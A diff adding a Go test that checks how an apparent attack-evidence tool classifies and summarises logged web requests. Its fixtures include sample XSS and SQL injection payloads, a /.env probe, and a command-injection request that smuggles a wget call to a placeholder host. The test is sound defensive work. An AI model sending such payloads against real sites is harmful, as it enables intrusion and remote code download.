@@ -256,6 +256,40 @@ func TestBuildCommentWeb(t *testing.T) {
 	}
 }
 
+// Requests that only look like an attack are named as such, and harmless ones
+// that an older version stored are left out.
+func TestBuildCommentSuspiciousWeb(t *testing.T) {
+	e := NewEvidence(CommentOptions{})
+	add := func(sec int, kind, detail string) {
+		e.Add(row("web", kind, sec, func(r *store.EventRow) { r.Detail = detail }))
+	}
+	add(0, "exploit", `GET /search?q=union+select+example HTTP/1.1`)
+	add(1, "probe", `GET /wp-admin/admin-ajax.php HTTP/1.1`)
+	if e.Count() != 0 || e.WebEnough(1) {
+		t.Fatalf("counted %d harmless requests", e.Count())
+	}
+	add(2, "suspicious", `GET /?a=\"><script>alert(1)</script> HTTP/1.1\nUser-Agent: Mozilla/5.0`)
+	add(3, "suspicious", `GET /?a=\"><script>alert(1)</script> HTTP/1.1\nUser-Agent: Mozilla/5.0`)
+	add(4, "suspicious", `GET /search?q=1'+or+1=1 HTTP/1.1`)
+	if e.WebEnough(3) || !e.WebEnough(2) {
+		t.Errorf("different requests: %v", e.webKeys)
+	}
+	add(5, "probe", `GET /.env HTTP/1.1`)
+	if !e.WebEnough(3) {
+		t.Errorf("different requests: %v", e.webKeys)
+	}
+	want := `Web: 4 malicious requests; probes for 1 sensitive path: /.env; attack patterns: XSS (x2), SQL injection; ` +
+		`e.g. "GET /?a=\"><script>alert(1)</script> HTTP/1.1".`
+	if got := e.Comment(); !strings.Contains(got, want) {
+		t.Errorf("comment:\n got %s\nwant …%s", got, want)
+	}
+	add(6, "exploit", `GET /?x=1;wget+http://a.example/x HTTP/1.1`)
+	want = `exploit attempts: command injection; attack patterns: XSS (x2), SQL injection; e.g. "GET /?x=1;wget+http://a.example/x HTTP/1.1".`
+	if got := e.Comment(); !strings.Contains(got, want) || !e.WebEnough(100) {
+		t.Errorf("comment:\n got %s\nwant …%s", got, want)
+	}
+}
+
 func TestBuildCommentMail(t *testing.T) {
 	var evs []store.EventRow
 	for i := 0; i < 30; i++ {
